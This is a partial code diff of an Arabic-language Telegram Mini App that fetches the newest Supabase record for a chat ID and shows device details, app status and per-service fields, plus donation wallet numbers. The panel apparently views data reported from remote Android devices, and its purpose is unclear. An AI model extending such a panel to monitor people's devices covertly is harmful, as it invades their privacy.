+        ...extra,
+      };
+      if (SUPABASE_PUBLISHABLE_KEY.startsWith("eyJ")) {
+        headers.Authorization = `Bearer ${SUPABASE_PUBLISHABLE_KEY}`;
+      }
+      return headers;
+    }
+
+    function mountImage(imgId, wrapId, url, fallbackIconId) {
+      const img = document.getElementById(imgId);
+      const wrap = document.getElementById(wrapId);
+      if (!url) {
+        img?.remove();
+        wrap.innerHTML = `<svg class="ico ico-lg"><use href="#${fallbackIconId}"/></svg>`;
+        return;
+      }
+      img.src = url;
+      img.onerror = () => {
+        img.remove();
+        wrap.innerHTML = `<svg class="ico ico-lg"><use href="#${fallbackIconId}"/></svg>`;
+      };
+    }
+
+    mountImage("devAvatarImg", "devAvatarWrap", DEV_AVATAR_URL, "i-crown");
+    mountImage("tgThumbImg", "tgThumbWrap", CHANNEL_AVATAR_URL, "i-chat");
+    mountImage("ytThumbImg", "ytThumbWrap", CHANNEL_AVATAR_URL, "i-external");
+
+    const tg = window.Telegram?.WebApp;
+    if (tg) { tg.ready(); tg.expand(); }
+
+    const urlParams = new URLSearchParams(window.location.search);
+    const tgUser = tg?.initDataUnsafe?.user || {};
+    const fullName = [tgUser.first_name, tgUser.last_name].filter(Boolean).join(" ") || "مستخدم تليجرام";
+    const userHandle = tgUser.username ? `@${tgUser.username}` : "غير متوفر";
+    const userPhotoUrl = urlParams.get("photo_url") || tgUser.photo_url || "";
+    const queryChatId = (urlParams.get("chat_id") || "").trim();
+    const autoChatId = queryChatId || (tgUser.id ? String(tgUser.id) : DEFAULT_CHAT_ID);
+
+    document.getElementById("tgName").textContent = fullName;
+    document.getElementById("tgUsername").textContent = userHandle;
+    mountImage("tgAvatarImg", "tgAvatarWrap", userPhotoUrl, "i-user");
+
+    const chatIdInput = document.getElementById("chatIdInput");
+    const statusMsg = document.getElementById("statusMsg");
+    const homeView = document.getElementById("homeView");
+    const detailView = document.getElementById("detailView");
+    const devView = document.getElementById("devView");
+
+    chatIdInput.value = autoChatId;
+    document.getElementById("chatIdDisplay").textContent = autoChatId;
+
+    let latestRecord = null;
+    let currentKey = null;
+
+    function switchView(view) {
+      homeView.classList.toggle("active", view === "home");
+      detailView.classList.toggle("active", view === "detail");
+      devView.classList.toggle("active", view === "dev");
+      window.scrollTo({ top: 0, behavior: "smooth" });
     }
 
     function formatTime(raw) {
-      if (!raw) return "-";
+      if (!raw) return "—";
       const str = String(raw).trim();
       if (/^\d{10,13}$/.test(str)) {
         const ms = str.length === 10 ? Number(str) * 1000 : Number(str);
@@ -171,90 +773,126 @@
       return Number.isNaN(d.getTime()) ? str : d.toLocaleString("ar-EG");
     }
 
-    async function loadLatest() {
-      const chatId = getActiveChatId();
-      const readyEl = document.getElementById("readyText");
-      readyEl.textContent = "جاري التحديث...";
-
+    async function fetchLatest(chatId) {
       const url =
         `${SUPABASE_URL}/rest/v1/user_submissions` +
         `?chat_id=eq.${encodeURIComponent(chatId)}` +
         `&select=id,chat_id,tv1,tv2,tv3,tv4,tv5,created_at` +
         `&order=id.desc&limit=1`;
+      const res = await fetch(url, { cache: "no-store", headers: supabaseHeaders() });
+      if (!res.ok) {
+        const body = await res.text().catch(() => "");
+        throw new Error(`HTTP ${res.status}${body ? `: ${body.slice(0, 120)}` : ""}`);
+      }
+      const rows = await res.json();
+      return rows[0] || null;
+    }
 
+    async function syncData(isCheck = false) {
+      const chatId = (chatIdInput.value || autoChatId || "").trim();
+      if (!chatId) {
+        statusMsg.textContent = "اكتب Chat ID أولاً.";
+        return null;
+      }
+      document.getElementById("chatIdDisplay").textContent = chatId;
+      statusMsg.textContent = "جاري سحب البيانات...";
       try {
-        const res = await fetch(url, {
-          cache: "no-store",
-          headers: {
-            apikey: SUPABASE_KEY,
-            Authorization: `Bearer ${SUPABASE_KEY}`,
-          },
-        });
-
-        if (!res.ok) {
-          readyEl.textContent = `خطأ ${res.status}`;
-          return;
+        const rec = await fetchLatest(chatId);
+        latestRecord = rec;
+        if (!rec) {
+          document.getElementById("subIdDisplay").textContent = "—";
+          document.getElementById("statusMetaDisplay").textContent = "لا توجد بيانات";
+          statusMsg.textContent = "لا يوجد سجل لهذا Chat ID.";
+          return null;
         }
-
-        const rows = await res.json();
-        if (!Array.isArray(rows) || rows.length === 0) {
-          latestRow = null;
-          document.getElementById("submissionId").textContent = "-";
-          document.getElementById("chatIdVal").textContent = chatId;
-          document.getElementById("statusTimeVal").textContent = "-";
-          readyEl.textContent = "لا توجد بيانات لهذا Chat ID";
-          return;
-        }
-
-        latestRow = rows[0];
-        document.getElementById("submissionId").textContent = latestRow.id ?? "-";
-        document.getElementById("chatIdVal").textContent = latestRow.chat_id ?? "-";
-
-        const statePart = latestRow.tv4 || "active";
-        const timePart = formatTime(latestRow.tv5 || latestRow.created_at);
-        document.getElementById("statusTimeVal").textContent = `${statePart} • ${timePart}`;
-
-        const deviceInfo = [latestRow.tv2, latestRow.tv1, latestRow.tv3 ? `Android ${latestRow.tv3}` : ""]
-          .filter(Boolean)
-          .join(" - ");
-        if (deviceInfo) document.getElementById("tgSub").textContent = deviceInfo;
-
-        readyEl.textContent = "تم التحديث ✅";
-      } catch (_) {
-        readyEl.textContent = "تعذر الاتصال";
+        const statusText = isCheck ? "checked" : (rec.tv4 || "active");
+        const formattedTime = formatTime(rec.tv5 || rec.created_at);
+        document.getElementById("subIdDisplay").textContent = rec.id ?? "—";
+        document.getElementById("statusMetaDisplay").textContent = `${statusText} | ${formattedTime}`;
+        statusMsg.textContent = "تم التحديث.";
+        return rec;
+      } catch (e) {
+        console.error(e);
+        statusMsg.textContent = `فشل الاتصال بـ Supabase (${e.message || "تحقق من المفتاح و RLS"}).`;
+        return null;
       }
     }
 
-    function sendAction(actionName) {
-      const chatId = getActiveChatId();
-      const payload = {
-        action: actionName,
-        chat_id: chatId,
-        submission_id: latestRow?.id ?? null,
-        tv1: latestRow?.tv1 ?? null,
-        tv2: latestRow?.tv2 ?? null,
-        tv3: latestRow?.tv3 ?? null,
-      };
+    function renderDetail(key, rec) {
+      const cfg = SERVICE_MAP[key];
+      const chatId = (chatIdInput.value || autoChatId || "—").trim();
+      const titleEl = document.getElementById("detailTitle");
+      titleEl.innerHTML = `<svg class="ico"><use href="#${cfg.icon}"/></svg>${cfg.label}`;
 
-      if (window.Telegram?.WebApp?.sendData) {
-        window.Telegram.WebApp.sendData(JSON.stringify(payload));
+      const formattedTime = formatTime(rec?.tv5 || rec?.created_at);
+      document.getElementById("detailChatId").textContent = chatId;
+      document.getElementById("detailSubId").textContent = rec?.id ?? "—";
+      document.getElementById("detailTime").textContent = formattedTime;
+      document.getElementById("detailStatus").textContent = key === "check" ? "checked" : (rec?.tv4 || "active");
+
+      if (key === "check") {
+        document.getElementById("detailContent").textContent = rec
+          ? `هل التطبيق مفتوح؟\nآخر إرسال: ${formattedTime}\nالحالة الحالية: ${rec.tv4 || "active"}`
+          : "لم يتم إرسال بيانات لهذا Chat ID بعد.";
+        document.getElementById("detailNote").textContent = "تم التحقق من أحدث سجل في قاعدة البيانات.";
+      } else {
+        const v = rec?.[cfg.field];
+        document.getElementById("detailContent").textContent = (v && String(v).trim()) ? String(v).trim() : "— فارغ —";
+        document.getElementById("detailNote").textContent = "";
       }
-      document.getElementById("readyText").textContent = `تم إرسال أمر ${actionName}`;
     }
 
-    const tgUser = window.Telegram?.WebApp?.initDataUnsafe?.user;
-    if (tgUser) {
-      document.getElementById("tgName").textContent =
-        [tgUser.first_name, tgUser.last_name].filter(Boolean).join(" ") || "مستخدم تليجرام";
-      if (tgUser.username) document.getElementById("tgSub").textContent = `@${tgUser.username}`;
+    async function copyText(text, label, targetStatusId = "supportStatus") {
+      const statusEl = document.getElementById(targetStatusId);
+      try {
+        await navigator.clipboard.writeText(text);
+        statusEl.textContent = `تم نسخ ${label}.`;
+      } catch {
+        statusEl.textContent = "تعذر النسخ تلقائياً، انسخها يدوياً.";
+      }
     }
 
-    if (window.Telegram?.WebApp) {
-      window.Telegram.WebApp.ready();
-      window.Telegram.WebApp.expand();
-    }
+    document.querySelectorAll(".service-btn").forEach((btn) => {
+      btn.addEventListener("click", async () => {
+        currentKey = btn.dataset.key;
+        switchView("detail");
+        renderDetail(currentKey, latestRecord);
+        const rec = await syncData(currentKey === "check");
+        renderDetail(currentKey, rec);
+      });
+    });
 
-    loadLatest();
+    document.getElementById("openDevBtn").addEventListener("click", () => {
+      document.getElementById("devStatus").textContent = "";
+      switchView("dev");
+    });
+
+    document.getElementById("devBackBtn").addEventListener("click", () => switchView("home"));
+
+    document.getElementById("copyChannelBtn").addEventListener("click", () => {
+      copyText(DEV_INFO.channelUrl, "رابط قناة التليجرام", "devStatus");
+    });
+
+    document.getElementById("copyYoutubeBtn").addEventListener("click", () => {
+      copyText(DEV_INFO.youtubeUrl, "رابط قناة اليوتيوب", "devStatus");
+    });
+
+    document.querySelectorAll(".wallet-item .copy-btn").forEach((btn) => {
+      btn.addEventListener("click", () => {
+        const num = btn.dataset.copy;
+        const name = num === SUPPORT_WALLETS.vodafone ? "فودافون كاش" : "اتصالات كاش";
+        copyText(num, name, "supportStatus");
+      });
+    });
+
+    document.getElementById("copyAllSupportBtn").addEventListener("click", () => {
+      const text = `فودافون كاش: ${SUPPORT_WALLETS.vodafone}\nاتصالات كاش: ${SUPPORT_WALLETS.etisalat}\nقريباً سوف يتوفر دفع PayPal`;
+      copyText(text, "بيانات الدعم", "supportStatus");
+    });
+
+    document.getElementById("backBtn").addEventListener("click", () => switchView("home"));
+    document.getElementById("syncBtn").addEventListener("click", () => syncData(false));
+    syncData(false);
   </script>
 </body>
 </html>
